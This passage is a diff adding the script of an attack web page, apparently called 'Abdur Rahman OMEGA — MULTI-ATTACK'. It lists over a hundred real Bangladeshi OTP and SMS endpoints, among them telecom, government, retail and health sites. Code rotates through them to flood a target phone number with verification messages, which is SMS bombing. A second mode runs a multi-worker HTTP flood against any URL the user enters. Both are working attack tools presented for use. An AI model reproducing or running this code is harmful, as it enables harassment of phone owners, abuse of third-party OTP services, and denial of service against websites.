+  ["API_NEW_27 - cms.surveylancer.com", "https://cms.surveylancer.com/api/app/v1/user/otp-send", {"phone": "z"}],
+  ["API_NEW_29 - frontendapi.kireibd.com", "https://frontendapi.kireibd.com/api/v2/send-login-otp", {"phone": "z"}],
+  ["API_NEW_30 - prod.saralifestyle.com", "https://prod.saralifestyle.com/api/Master/SendTokenV1", {"phone": "z"}],
+  ["API_NEW_31 - www.jayabaji3.com", "https://www.jayabaji3.com/api/user/new-mobile-request", {"phone": "z"}],
+  ["API_NEW_32 - www.pkluck2.com", "https://www.pkluck2.com/wps/verification/sms/register", {"phone": "z"}],
+  ["API_NEW_33 - w8team.top", "https://w8team.top/api/sipcal/call1.php?number=", {}],
+  ["API_NEW_34 - webloginda.grameenphone.com", "https://webloginda.grameenphone.com/backend/api/v1/otp", {"phone": "z"}],
+  ["API_NEW_35 - api.motionview.com.bd", "https://api.motionview.com.bd/api/send-otp-phone-signup", {"phone": "z"}],
+  ["API_NEW_37 - cms.beautybooth.com.bd", "https://cms.beautybooth.com.bd/api/v2/auth/register-new", {"phone": "z"}],
+  ["API_NEW_38 - cms.beta.praavahealth.com", "https://cms.beta.praavahealth.com/api/v2/user/register/", {"phone": "z"}],
+  ["API_NEW_39 - fabrilifess.com", "https://fabrilifess.com/api/wp-json/wc/v2/user/register", {"phone": "z"}],
+  ["API_NEW_40 - www.bdstall.com", "https://www.bdstall.com/userRegistration/save_otp_info/", {"phone": "z"}],
+  ["API_NEW_41 - api-merchant.carrybee.com", "https://api-merchant.carrybee.com/api/v2/forget-password", {"phone": "z"}],
+  ["API_NEW_42 - fundesh.com.bd", "https://fundesh.com.bd/api/auth/generateOTP?service_key=", {"msisdn": "c"}],
+  ["API_NEW_43 - mybtcl.btcl.gov.bd", "https://mybtcl.btcl.gov.bd/api/bcare/anonym/sendOTP.json", {"phone": "z"}],
+  ["API_NEW_44 - mybtcl.btcl.gov.bd", "https://mybtcl.btcl.gov.bd/api/ecare/anonym/sendOTP.json", {"phone": "z"}],
+  ["API_NEW_45 - ultimateasiteapi.com", "https://ultimateasiteapi.com/api/forget-customer-password", {"phone": "z"}],
+  ["API_NEW_47 - api.chardike.com", "https://api.chardike.com/api/3f8d1e74-9a5c-4f2d-a7b1-6c8e2d91f4ab/", {"phone": "z"}],
+  ["API_NEW_48 - api.mygp.cinematic.mobi", "https://api.mygp.cinematic.mobi/api/v1/send-common-otp/wap/", {"phone": "z"}],
+  ["API_NEW_49 - bajistar.com:1443", "https://bajistar.com:1443/public/api/v1/getOtp?recipient=", {}],
+  ["API_NEW_50 - fabrilifess.com", "https://fabrilifess.com/api/wp-json/wc/v2/user/phone-login/", {"phone": "z"}],
+  ["API_NEW_51 - ali2bd-api.service.moveon.global", "https://ali2bd-api.service.moveon.global/api/consumer/v1/auth/login", {"phone": "z"}],
+  ["API_NEW_52 - distribution.hishabee.business", "https://distribution.hishabee.business/api/app/v1/auth/number-check", {"number": "z"}],
+  ["API_NEW_53 - api.ecommerce.esquireelectronicsltd.com", "https://api.ecommerce.esquireelectronicsltd.com/api/otp/generate-otp", {"phone": "z"}],
+  ["API_NEW_54 - api.ghoorilearning.com", "https://api.ghoorilearning.com/api/auth/signup/otp?_app_platform=web", {}],
+  ["API_NEW_55 - othoba.com (page)", "https://othoba.com/registerresult/5?returnUrl=%2F", {}],
+  ["API_NEW_56 - tethys.trucklagbe.com", "https://tethys.trucklagbe.com/tl_gateway/tl_login/128/checkUserStatus", {"phone": "z"}],
+  ["API_NEW_57 - storeapi.electronicsbangladesh.com", "https://storeapi.electronicsbangladesh.com/api/auth/send-otp-for-login", {"phone": "z"}],
+  ["API_NEW_58 - api-dynamic.chorki.com", "https://api-dynamic.chorki.com/v1/auth/login?country=BD&platform=mobile", {}],
+  ["API_NEW_59 - api.cartup.com", "https://api.cartup.com/customer/api/v1/customer/auth/new-onboard/signup", {"phone": "z"}],
+  ["API_NEW_60 - api.redx.com.bd", "https://api.redx.com.bd/v1/merchant/registration/generate-registration-otp", {"phone": "z"}],
+  ["API_NEW_61 - medai-app.medaicloud.live", "https://medai-app.medaicloud.live/api/v1/accounts/user/continue_with_phone", {"phone": "z"}],
+  ["API_NEW_62 - api.khaasfood.com", "https://api.khaasfood.com/api/app/one-time-passwords/token?username=", {}],
+  ["API_NEW_63 - api.deeptoplay.com", "https://api.deeptoplay.com/v2/auth/login?country=BD&platform=web&language=en", {}],
+  ["API_NEW_64 - api.win2gain.com", "https://api.win2gain.com/api/Users/RequestOtp?otpEvent=SignUp", {"msisdn": "z"}],
+  ["API_NEW_65 - api.ghoorilearning.com", "https://api.ghoorilearning.com/api/auth/signup/otp?_app_platform=web&_lang=bn", {}],
+  ["API_NEW_66 - backoffice.ecourier.com.bd", "https://backoffice.ecourier.com.bd/api/web/individual-send-otp?mobile=", {}],
+  ["API_NEW_67 - api.bdkepler.com", "https://api.bdkepler.com/api_middleware-0.0.1-RELEASE/registration-generate-otp", {"phone": "z"}],
+  ["API_NEW_69 - meenabazardev.com", "https://meenabazardev.com/api/mobile/front/send/otp?type=login", {"CellPhone": "z"}],
+  ["API_NEW_70 - bikroy.com", "https://bikroy.com/data/phone_number_login/verifications/phone_login", {"number": "z"}],
+  ["API_NEW_71 - mybdjobsorchestrator.bdjobs.com", "https://mybdjobsorchestrator.bdjobs.com/api/CreateAccountOrchestrator/CreateAccount", {"phone": "z"}],
+  ["API_NEW_72 - api.ecommerce.esquireelectronicsltd.com", "https://api.ecommerce.esquireelectronicsltd.com/api/user/check-user-for-registration", {"phone": "z"}],
+  ["API_NEW_73 - api-dynamic.bioscopelive.com", "https://api-dynamic.bioscopelive.com/v2/auth/login?country=BD&platform=web&language=en", {}],
+  ["API_NEW_74 - go-app.paperfly.com.bd", "https://go-app.paperfly.com.bd/merchant/api/react/registration/request_registration.php", {"phone": "z"}],
+  ["API_NEW_75 - 103.4.145.86:8096", "http://103.4.145.86:8096/api/app/v1/otp/send", {"phone": "z"}],
+  ["API_NEW_76 - accountkit.sheba.xyz", "https://accountkit.sheba.xyz/api/shoot-otp", {"phone": "z"}],
+  ["API_NEW_77 - admin.china2bd.com.bd", "https://admin.china2bd.com.bd/api/send-otp/", {"phone": "z"}],
+  ["API_NEW_78 - admin.shebaelectronics.co", "https://admin.shebaelectronics.co/api/customer/register/send-otp", {"phone": "z"}],
+  ["API_NEW_79 - api-merchant.carrybee.com", "https://api-merchant.carrybee.com/api/v2/merchant/register", {"phone": "z"}],
+  ["API_NEW_80 - api.apex4u.com", "https://api.apex4u.com/api/auth/login", {"phone": "z"}],
+  ["API_NEW_81 - api.binge.buzz", "https://api.binge.buzz/api/v4/auth/otp/send", {"phone": "z"}],
+
+  // ===== FROM sms.py (decoded) — সব API যোগ করা হয়েছে =====
+  ["GP WebLogin (py)", "https://webloginda.grameenphone.com/backend/api/v1/otp", {"msisdn": "z"}],
+  ["GP Call OTP (py)", "https://webloginda.grameenphone.com/backend/api/v1/call-otp", {"msisdn": "z"}],
+  ["GP Flexiplan (py)", "https://gpwebms.grameenphone.com/api/v1/flexiplan-purchase/activation", {"msisdn": "z", "bundle_id": 60817}],
+  ["GP FWA (py)", "https://gpfi-api.grameenphone.com/api/v1/fwa/request-for-otp", {"phone": "z", "email": "", "language": "en"}],
+  ["GP MyGP App (py)", "https://mygp.app/api/v1/auth/request-otp", {"msisdn": "z"}],
+  ["BTCL MyBTCL (py)", "https://mybtcl.btcl.gov.bd/api/ecare/anonym/sendOTP.json", {"phoneNbr": "z", "OTPType": 1}],
+  ["BTCL PhoneBill (py)", "https://phonebill.btcl.com.bd/api/bcare/anonym/sendOTP.json", {"phoneNbr": "z", "OTPType": 1}],
+  ["BTCL BDIA (py)", "https://bdia.btcl.com.bd/client/client/registrationMobVerification-2.jsp", {"actionType": "otpSend", "mobileNo": "z"}],
+  ["Robi Login (py)", "https://www.robi.com.bd/api/auth/otp/send", {"msisdn": "z"}],
+  ["Ribi OTP (py)", "https://www.robi.com.bd/en/api/send-otp", {"msisdn": "z", "service": "login"}],
+  ["Airtel BD (py)", "https://api.bd.airtel.com/v1/account/login/otp", {"phone_number": "e80"}],
+  ["Airtel Register (py)", "https://api.bd.airtel.com/v1/account/register/otp", {"phone_number": "e80"}],
+  ["Teletalk (py)", "https://www.teletalk.com.bd/api/send-otp", {"mobile": "z"}],
+  ["Bioscope Plus (py)", "https://api-dynamic.bioscopelive.com/v2/auth/login?country=BD&platform=web&language=en", {"number": "p80"}],
+  ["Chorki (py)", "https://api-dynamic.chorki.com/v2/auth/login?country=BD&platform=web&language=en", {"number": "p80"}],
+  ["Deepto Play (py)", "https://api.deeptoplay.com/v2/auth/login?country=BD&platform=web&language=en", {"number": "p80"}],
+  ["MyGP Cinema (py)", "https://api.mygp.cinematic.mobi/api/v1/send-common-otp-wap/", {"msisdn": "z"}],
+  ["Binge BD (py)", "https://api.binge.com.bd/api/v1/auth/otp/send", {"mobile": "e80"}],
+  ["Hoichoi (py)", "https://hoichoi.com/bd/api/login-request-otp", {"mobile": "e80", "country": "BD"}],
+  ["Addatimes (py)", "https://addatimes.com/api/v1/auth/login", {"phone": "e80"}],
+  ["iScreen BD (py)", "https://api.iscreen.com/auth/otp", {"phone": "e80"}],
+  ["Rokomari (py)", "https://www.rokomari.com/otp/send", {}],
+  ["Pickaboo (py)", "https://www.pickaboo.com/rest/default/V1/customer-check/exist", {"mobile": "z"}],
+  ["Amarbay (py)", "https://backend.amarbay.com/user/find_user_by_phone/", {"phone_number": "z"}],
+  ["Shwapno (py)", "https://www.shwapno.com/api/auth", {"phoneNumber": "p80"}],
+  ["Meena Bazar (py)", "https://mbonlineapi.com/api/front/send/otp", {"CellPhone": "z", "type": "login"}],
+  ["Zipper BD (py)", "https://www.zipper.com.bd/api/v1/sms/send-otp", {"phone": "e80"}],
+  ["Klassy BD (py)", "https://api.klassy.com.bd/client/v2/public/user/register/send/otp", {"phone": "z"}],
+  ["Offbeat BD (py)", "https://offbeatbd.shop/my-account/register", {"name": "SX", "phone": "z", "email": "sx@sx.com", "password": "Sx123@"}],
+  ["Swap BD (py)", "https://api.swap.com.bd/api/v1/send-otp/v2", {"phone": "z"}],
+  ["Othoba (py)", "https://www.othoba.com/api/login/phone-otp", {"phone": "z"}],
+  ["Daraz BD (py)", "https://gw-api.daraz.bd/rest/v2/otp/request", {"mobile": "z"}],
+  ["Evaly (py)", "https://api.evaly.com/api/send-otp", {"phone": "z"}],
+  ["Priyoshop (py)", "https://api.priyoshop.com/auth/otp/send", {"mobile": "z"}],
+  ["Bagdoom (py)", "https://www.bagdoom.com/api/auth/otp/send", {"phone": "z"}],
+  ["Bikroy (py)", "https://bikroy.com/data/phone_number_login/verifications/phone_login?phone=", {}],
+  ["Khaas Food (py)", "https://www.khaasfood.com/api/auth/request-otp", {"username": "z"}],
+  ["Chardike (py)", "https://api.chardike.com/api/chardike-login-need", {"phone": "z", "otp_type": "login", "from_request": "web"}],
+  ["Diamond World (py)", "https://www.diamondworldltd.com/web/commonRest/generateOTP.json", {"mobileNo": "z", "type": "SIGNUP"}],
+  ["Wafilife (py)", "https://www.wafilife.com/api/auth/send-otp", {"mobileNumber": "z"}],
+  ["BD89 (py)", "https://www.bd89.biz/wps/v2/verification/sms/send", {"countryDialingCode": "880", "mobileNum": "c", "operationType": 5}],
+  ["Ajkerdeal (py)", "https://ajkerdeal.com/api/auth/send-otp", {"phone": "z"}],
+  ["Paikaree (py)", "https://backapi.paikaree.com.bd/api/register-pin", {"phone": "z", "branch_id": "1"}],
+  ["Amargram (py)", "https://amargram.com/api/send-otp", {"phone": "z"}],
+  ["Cellbazar (py)", "https://www.cellbazar.com/api/send-otp", {"phone": "z"}],
+  ["Kaymu (py)", "https://www.kaymu.com.bd/api/send-otp", {"phone": "z"}],
+  ["Arogga (py)", "https://api.arogga.com/auth/v1/sms/send/", {"mobile": "z", "fcmToken": "", "referral": ""}],
+  ["MedEasy (py)", "https://api.medeasy.health/api/send-otp/", {}],
+  ["Shohoz Health (py)", "https://api.shohozhealth.com/auth/otp/send", {"phone": "z"}],
+  ["ePharma (py)", "https://epharma.com.bd/authentication/send-otp", {"number": "p8"}],
+  ["Lazz Pharma (py)", "https://www.lazzpharma.com/MessagingArea/OtpMessage/WebUpdatePassword", {"ActivityId": "b484bfcb", "Phone": "z"}],
+  ["Renix Care (py)", "https://renixapi.renixcare.com/sms-api/send-otp", {"phone": "z"}],
+  ["Care Box (py)", "https://www.api-care-box.click/api/user/register/", {"Name": "SX", "Phone": "p80"}],
+  ["The Clinicall (py)", "https://theclinicall.com/bkapi/auth/user/otp/signin", {"countryCode": "BD", "dialCode": "880", "phone": "c"}],
+  ["Osudpotro (py)", "https://api.osudpotro.com/api/v1/users/send_otp", {"mobile": "p8", "deviceToken": "web", "language": "en", "os": "web"}],
+  ["Sailor Clothing (py)", "https://backend.sailor.clothing/api/v2/auth/password/forget_request", {"email_or_phone": "z", "send_code_by": "phone"}],
+  ["Skin Care Shop (py)", "https://skincareshop.com.bd/wp-admin/admin-ajax.php", {"action": "digits_forms_ajax", "type": "register", "phone": "z", "digits_reg_name": "SX", "dig_otp": "otp", "sub_action": "sms_otp"}],
+  ["Pathao (py)", "https://foodwebapi.pathao.com/auth/get-otp", {"country_prefix": "880", "national_number": "10", "country_id": 1, "client_id": "2687095256"}],
+  ["RedX (py)", "https://api.redx.com.bd/v1/merchant/registration/generate-registration-otp", {"phoneNumber": "z"}],
+  ["Paperfly (py)", "https://go-app.paperfly.com.bd/merchant/api/react/registration/request_registration.php", {"full_name": "V4Z", "company_name": "SX", "email_address": "dark", "phone_number": "z"}],
+  ["eCourier (py)", "https://backoffice.ecourier.com.bd/api/web/individual-send-otp", {}],
+  ["Sundarban Courier (py)", "https://sundarbancourier.com/api/v1/auth/otp", {"phone": "z"}],
+  ["Shombhob (py)", "https://shombhob.com/api/otp-login", {"phone": "z"}],
+  ["Steadfast (py)", "https://steadfastcourier.com/api/auth/request-otp", {"phone": "z"}],
+  ["Kuri er Kotha (py)", "https://kurierkotha.com/api/login/otp", {"phone": "z"}],
+  ["Shikho (py)", "https://api.shikho.com/auth/v2/send/sms", {"phone": "e80", "type": "student", "auth_type": "signup", "vendor": "shikho"}],
+  ["Ghoori Learning (py)", "https://api.ghoorilearning.com/api/auth/signup/otp", {"mobile_no": "z"}],
+  ["Bohubrihi (py)", "https://bb-api.bohubrihi.com/public/activity/otp", {"phone": "z", "intent": "login"}],
+  ["Ostad App (py)", "https://api.ostad.app/api/v2/user/with-otp", {"msisdn": "z"}],
+  ["Roots Register (py)", "https://api.rootsedulive.com/v2/auth/register", {"name": "SX", "phone": "e80", "email": "@v4zras.com", "password": "Sx123@"}],
+  ["Roots Forget (py)", "https://api.rootsedulive.com/v2/auth/forget-password", {"phone": "e80"}],
+  ["English Moja (py)", "https://api.englishmojabd.com/api/v1/auth/phone/check", {"phone": "p80"}],
+  ["iEducation (py)", "https://www.ieducationbd.com/api/account/check_user", {"mobile": "z"}],
+  ["ACS School (py)", "https://8t09wa0n0a.execute-api.ap-south-1.amazonaws.com/poc/api/v1/otp/send", {"phone": "z"}],
+  ["Mojaru (py)", "https://new.mojaru.com/api/student/registration", {"mobile_or_email": "z"}],
+  ["10 Min School (py)", "https://api.10minuteschool.com/api/v1/auth/otp/send", {"phone": "e80"}],
+  ["Fundesh (py)", "https://fundesh.com.bd/api/auth/generateOTP?service_key=", {"msisdn": "c"}],
+  ["Hishabee (py)", "https://app.hishabee.business/api/V2/otp/send", {}],
+  ["AppLink (py)", "https://apps.applink.com.bd/appstore-v4-server/login/otp/request", {"msisdn": "e8"}],
+  ["Garibook (py)", "https://api.garibookadmin.com/api/v3/user/login", {"mobile": "z", "recaptcha_token": "x", "channel": "web"}],
+  ["Sheba (py)", "https://accountkit.sheba.xyz/api/shoot-otp", {"mobile": "p8", "app_id": "8329815A6D1AE6DD", "api_token": "z76Xn2J8Ks"}],
+  ["Apex4U (py)", "https://api.apex4u.com/api/auth/login", {"phoneNumber": "z"}],
+  ["Rang BD (py)", "https://api.rang-bd.com/api/auth/otp", {"phone": "z"}],
+  ["Virgo BD (py)", "https://backend.virgobd.com/api/v2/auth/signup", {"country_code": "BD", "phone": "z", "email": "rashd.com", "password": "Sx123@"}],
+  ["Choice Legacy (py)", "https://choicelegacy.com.bd/apps/choice-legacy-prod/customer/account/send-otp", {"phone": "p80", "register": true}],
+  ["Isho (py)", "https://www.isho.com/register_otp", {"phone": "z", "email": "@v4zrashd.com"}],
+  ["BD Tickets (py)", "https://api.bdtickets.com:20100/v1/auth", {"createUserCheck": true, "phoneNumber": "p8", "applicationChannel": "WEB_APP"}],
+  ["Nexthand (py)", "https://api.nexthand.com/api/send-otp", {"check_type": "phone_number", "email": "", "phone_number": "z"}],
+  ["Sumash Tech (py)", "https://www.sumash tech.com/api/send-otp", {"username": "z", "purpose": "registration", "channel": "SMS"}],
+  ["Ilyn Global (py)", "https://api.ilynglobal.com/auth/signup", {}],
+  ["Kirei BD (py)", "https://frontendapi.kireibd.com/api/v2/send-login-otp", {"email": "z"}],
+  ["Apple Gadgets (py)", "https://storeapi.applegadgetsbd.com/api/customer/otp", {"contact": "z"}],
+  ["Camera Bazar (py)", "https://api.camerabazar.net/api/auth/phone-code", {"phone": "z", "purpose": "register"}],
+  ["PCB Store (py)", "https://admin.pcbstore.net/api/registraton", {"name": "SX", "email": "dark.com", "phone": "z", "password": "Sx123@"}],
+  ["Priyoshikkhaloy (py)", "https://app.priyoshikkhaloy.com/api/user/register-login.php", {"mobile": "z"}],
+  ["TimeZone BD (py)", "https://backend.timezonebd.com/api/v1/user/otp-login", {"phone": "z"}],
+  ["Win2Gain (py)", "https://api.win2gain.com/api/Users/RequestOtp", {}],
+  ["PBS (py)", "https://apialpha.pbs.com.bd/api/OTP/generateOTP", {"userPhone": "z", "otp": ""}],
+  ["Mevrik (py)", "https://channels.mevrik.com:4202/api/v1/claim-session", {"data": {"user_ref": "z", "name": "SX"}}],
+  ["Shohoz Bus (py)", "https://api.shohoz.com/bus/api/send-otp", {"phone": "z"}],
+  ["Shohoz Launch (py)", "https://api.shohoz.com/launch/api/send-otp", {"phone": "z"}],
+  ["Shohoz Train (py)", "https://api.shohoz.com/train/api/send-otp", {"phone": "z"}],
+  ["GP Flexi Another (py)", "https://gpwebms.grameenphone.com/api/v1/flexiplan-purchase/activation", {"msisdn": "z", "bundle_id": 12345}],
+  ["GP FWA 2 (py)", "https://gpfi-api.grameenphone.com/api/v1/fwa/request-for-otp", {"phone": "z", "email": "", "language": "en"}]
+];
+
+// ============================================================
+//  DOM refs
+// ============================================================
+const phoneInput = document.getElementById('phoneInput');
+const urlInput = document.getElementById('urlInput');
+const startBtn = document.getElementById('startBtn');
+const stopBtn = document.getElementById('stopBtn');
+const statusText = document.getElementById('statusText');
+const statusDot = document.getElementById('statusDot');
+const totalCount = document.getElementById('totalCount');
+const okCount = document.getElementById('okCount');
+const failCount = document.getElementById('failCount');
+const rateCount = document.getElementById('rateCount');
+const progressFill = document.getElementById('progressFill');
+const progressLabel = document.getElementById('progressLabel');
+const bannerText = document.getElementById('bannerText');
+const logConsole = document.getElementById('logConsole');
+const logCount = document.getElementById('logCount');
+const bgAudio = document.getElementById('bgAudio');
+const modeSwitchBtns = document.querySelectorAll('.mode-switch-btn');
+const smsSpeedBtns = document.querySelectorAll('#smsSpeedRow .speed-btn');
+const ddosSpeedBtns = document.querySelectorAll('#ddosSpeedRow .speed-btn');
+
+// ============================================================
+//  STATE
+// ============================================================
+let currentMode = 'sms';
+let smsSpeed = 'fast';
+let ddosSpeed = 'med';
+let isRunning = false;
+let isStopping = false;
+
+let attackInterval = null;
+let statsInterval = null;
+let currentApiIndex = 0;
+const stats = { total:0, ok:0, fail:0, startTime:null };
+let logEntries = 0;
+
+const ddosWorkers = [];
+
+// ============================================================
+//  🎵 AUDIO — plain, exactly like the simple player file
+// ============================================================
+bgAudio.volume = 0.5;
+bgAudio.loop = true;
+
+function playBgm(){
+  if (!bgAudio.src) return;
+  const p = bgAudio.play();
+  if (p && p.catch) p.catch(()=>{ /* autoplay block; nothing to do */ });
+}
+
+// ============================================================
+//  ভিজ্যুয়ালাইজার (fake, driven by running state — no audio graph)
+// ============================================================
+const vizBars = document.getElementById('vizBars');
+for (let i=0;i<32;i++){
+  const b = document.createElement('div');
+  b.className = 'bar';
+  vizBars.appendChild(b);
+}
+const bars = vizBars.querySelectorAll('.bar');
+function animateBars(){
+  requestAnimationFrame(animateBars);
+  bars.forEach(bar=>{
+    bar.style.height = isRunning ? (3+Math.random()*8)+'px' : '3px';
+    bar.classList.toggle('on', isRunning && Math.random()>0.6);
+  });
+}
+animateBars();
+
+// ============================================================
+//  লাইভ লগ
+// ============================================================
+function pushLog(label, target, success, statusCode){
+  const now = new Date();
+  const ts = now.toTimeString().slice(0,8);
+  const cls = success ? 'ok' : 'fail';
+  const resText = success ? (statusCode + ' OK ✓') : (statusCode ? statusCode + ' FAIL ✗' : 'ERR ✗');
+
+  const empty = logConsole.querySelector('.log-line.empty');
+  if (empty) empty.remove();
+
+  const line = document.createElement('div');
+  line.className = 'log-line';
+  line.innerHTML =
+    '<span class="ts">['+ts+']</span>'+
+    '<span class="api">'+label+'</span>'+
+    '<span class="phone">→ '+target+'</span>'+
+    '<span class="res '+cls+'">'+resText+'</span>';
+  logConsole.appendChild(line);
+  logEntries++;
+  logConsole.scrollTop = logConsole.scrollHeight;
+  while (logConsole.children.length > 200) logConsole.removeChild(logConsole.firstChild);
+  logCount.textContent = logEntries + ' এন্ট্রি';
+}
+
+function setStatus(state, text){
+  statusText.textContent = 'STATUS: ' + text;
+  statusDot.className = 'status-dot' + (state === 'running' ? ' on' : '');
+  progressLabel.textContent = text;
+}
+function banner(msg){ bannerText.textContent = msg; }
+
+// ============================================================
+//  MODE SWITCH
+// ============================================================
+modeSwitchBtns.forEach(btn => {
+  btn.addEventListener('click', function(){
+    if (isRunning){ banner('⛔ আগে STOP করো'); return; }
+    modeSwitchBtns.forEach(b => b.classList.remove('active'));
+    this.classList.add('active');
+    currentMode = this.dataset.panel;
+    document.querySelectorAll('.panel').forEach(p => p.classList.remove('active'));
+    document.getElementById('panel-' + currentMode).classList.add('active');
+    totalCount.textContent = '0'; okCount.textContent = '0';
+    failCount.textContent = '0'; rateCount.textContent = '0/s';
+    banner(currentMode === 'sms' ? '📱 SMS মোড প্রস্তুত' : '🌐 DDoS মোড প্রস্তুত');
+  });
+});
+
+smsSpeedBtns.forEach(btn => {
+  btn.addEventListener('click', function(){
+    if (isRunning){ banner('⛔ আগে STOP করো'); return; }
+    smsSpeedBtns.forEach(b => b.classList.remove('active'));
+    this.classList.add('active');
+    smsSpeed = this.dataset.speed;
+  });
+});
+
+ddosSpeedBtns.forEach(btn => {
+  btn.addEventListener('click', function(){
+    if (isRunning){ banner('⛔ আগে STOP করো'); return; }
+    ddosSpeedBtns.forEach(b => b.classList.remove('active'));
+    this.classList.add('active');
+    ddosSpeed = this.dataset.speed;
+  });
+});
+
+// ============================================================
+//  SMS helpers
+// ============================================================
+function getPhone(){
+  let raw = phoneInput.value.replace(/\D/g, '');
+  if (raw.length < 10){ banner('❌ ১০ ডিজিট দাও'); return null; }
+  if (raw.length > 10) raw = raw.slice(-10);
+  return raw;
+}
+function buildPayload(api, phone){
+  const params = api[2]; const payload = {};
+  for (let key in params){
+    let val = params[key];
+    if (val === 'z') val = phone;
+    else if (val === 'e80') val = '88' + phone;
+    else if (val === 'p80') val = '+880' + phone;
+    else if (val === 'c') val = '880' + phone;
+    else if (val === 'p8') val = '880' + phone;
+    else if (val === 'e8') val = '88' + phone;
+    else if (val === '10') val = phone.slice(-10);
+    payload[key] = val;
+  }
+  return payload;
+}
+async function sendSmsRequest(api, phone){
+  try {
+    const res = await fetch(api[1], {
+      method: 'POST',
+      headers: {'Content-Type':'application/json','User-Agent':'Mozilla/5.0'},
+      body: JSON.stringify(buildPayload(api, phone))
+    });
+    return { success: res.status>=200 && res.status<400, status: res.status };
+  } catch(e){ return { success:false, status:0 }; }
+}
+async function smsTick(){
+  if (!isRunning || isStopping || currentMode !== 'sms') return;
+  const phone = getPhone();
+  if (!phone){ stopAll(); return; }
+  const api = API_LIST[currentApiIndex % API_LIST.length];
+  currentApiIndex++;
+  const r = await sendSmsRequest(api, phone);
+  stats.total++;
+  if (r.success) stats.ok++; else stats.fail++;
+  pushLog(api[0], '+880'+phone, r.success, r.status);
+}
+
+// ============================================================
+//  DDoS helpers
+// ============================================================
+function getUrl(){
+  let url = urlInput.value.trim();
+  if (!url){ banner('❌ URL দাও'); return null; }
+  if (!/^https?:\/\//i.test(url)) url = 'https://' + url;
+  try { new URL(url); } catch(e){ banner('❌ ভুল URL'); return null; }
+  return url;
+}
+
+const DDOS_SPEEDS = {
+  low:   { threads: 3,  delayMs: 100 },
+  med:   { threads: 10, delayMs: 20 },
+  high:  { threads: 30, delayMs: 3 },
+  extreme:{ threads: 60, delayMs: 0 }
+};
+
+function sleep(ms){ return new Promise(r => setTimeout(r, ms)); }
+
+async function ddosWorker(workerObj, url, delayMs, idx){
+  const hostname = (()=>{try{return new URL(url).hostname;}catch(_){return 'URL';}})();
+  while (workerObj.running){
+    if (!isRunning || isStopping || currentMode !== 'ddos') return;
+
+    const t0 = performance.now();
+    try {
+      const q = '?t=' + Date.now() + '&r=' + Math.random().toString(36).slice(2,8);
+      const finalUrl = url + (url.includes('?') ? '&' : '') + q.slice(1);
+
+      await fetch(finalUrl, {
+        method: 'GET',
+        mode: 'no-cors',
+        cache: 'no-store'
+      }).catch(() => { });
+
+      stats.total++;
+      stats.ok++;
+      pushLog('W'+idx, hostname, true, 200);
+
+    } catch(e){
+      stats.total++;
+      stats.fail++;
+      pushLog('W'+idx, hostname, false, 0);
+    }
+
+    const dt = performance.now() - t0;
+    const wait = Math.max(0, delayMs - dt);
+    if (wait > 0) await sleep(wait);
+    else await sleep(0);
+  }
+}
+
+// ============================================================
+//  STATS LOOP
+// ============================================================
+function updateStats(){
+  totalCount.textContent = stats.total;
+  okCount.textContent = stats.ok;
+  failCount.textContent = stats.fail;
+  const total = stats.total || 1;
+  progressFill.style.width = Math.min(100, Math.round((stats.ok/total)*100)) + '%';
+  if (stats.startTime){
+    const elapsed = (Date.now() - stats.startTime)/1000;
+    if (elapsed > 0) rateCount.textContent = (stats.total/elapsed).toFixed(1) + '/s';
+  }
+}
+
+// ============================================================
+//  START / STOP
+// ============================================================
+function startAll(){
+  if (isRunning){ banner('⚠️ ইতিমধ্যে চলছে'); return; }
+
+  if (currentMode === 'sms'){
+    const phone = getPhone();
+    if (!phone) return;
+    stats.total=0; stats.ok=0; stats.fail=0; stats.startTime=Date.now(); currentApiIndex=0;
+    isRunning = true;
+    setStatus('running', 'SMS BOMB → +880'+phone);
+    banner('🔥 SMS অ্যাটাক চলছে → +880'+phone);
+    playBgm();
+
+    const speeds = { fast:60, slow:30, insane:120 };
+    const intervalMs = Math.max(5, Math.floor(1000/speeds[smsSpeed]));
+    for (let i=0;i<Math.min(10, speeds[smsSpeed]);i++) setTimeout(smsTick, i*5);
+    attackInterval = setInterval(smsTick, intervalMs);
+
+  } else {
+    const url = getUrl();
+    if (!url) return;
+    stats.total=0; stats.ok=0; stats.fail=0; stats.startTime=Date.now();
+    isRunning = true;
+    setStatus('running', 'DDoS → '+new URL(url).hostname);
+    banner('🔥 DDoS চলছে → '+new URL(url).hostname);
+    playBgm();
+
+    const cfg = DDOS_SPEEDS[ddosSpeed];
+    for (let i=0;i<cfg.threads;i++){
+      const workerObj = { running: true };
+      ddosWorkers.push(workerObj);
+      ddosWorker(workerObj, url, cfg.delayMs, i+1);
+    }
+  }
+
+  startBtn.disabled = true;
+  stopBtn.disabled = false;
+  phoneInput.disabled = true;
+  urlInput.disabled = true;
+
+  statsInterval = setInterval(() => {
+    if (!isRunning || isStopping){ clearInterval(statsInterval); return; }
+    updateStats();
+  }, 1000);
+}
+
+function stopAll(){
+  if (!isRunning){ banner('⚠️ কোনো অ্যাটাক চলছে না'); return; }
+  isStopping = true;
+  isRunning = false;
+
+  clearInterval(attackInterval);
+  clearInterval(statsInterval);
+
+  ddosWorkers.forEach(w => w.running = false);
+  ddosWorkers.length = 0;
+
+  startBtn.disabled = false;
+  stopBtn.disabled = true;
+  phoneInput.disabled = false;
+  urlInput.disabled = false;
+  setStatus('idle', 'STOPPED');
+  banner('💀 থেমে গেছে — ' + stats.ok + ' সফল / ' + stats.total + ' মোট');
+  isStopping = false;
+  updateStats();
+}
+
+startBtn.addEventListener('click', startAll);
+stopBtn.addEventListener('click', stopAll);
+phoneInput.addEventListener('keydown', e => { if (e.key === 'Enter' && !isRunning) startAll(); });
+urlInput.addEventListener('keydown', e => { if (e.key === 'Enter' && !isRunning) startAll(); });
+phoneInput.focus();
+
+console.log('☠️ Abdur Rahman OMEGA — MULTI-ATTACK');
+console.log('💀 APIs Loaded: ' + API_LIST.length);
+console.log('🌐 DDoS: Layer 7 HTTP flood enabled');
+console.log('🎵 BGM: song.mp3 (START-এ বাজবে)');
+</script>
+</body>
+</html>
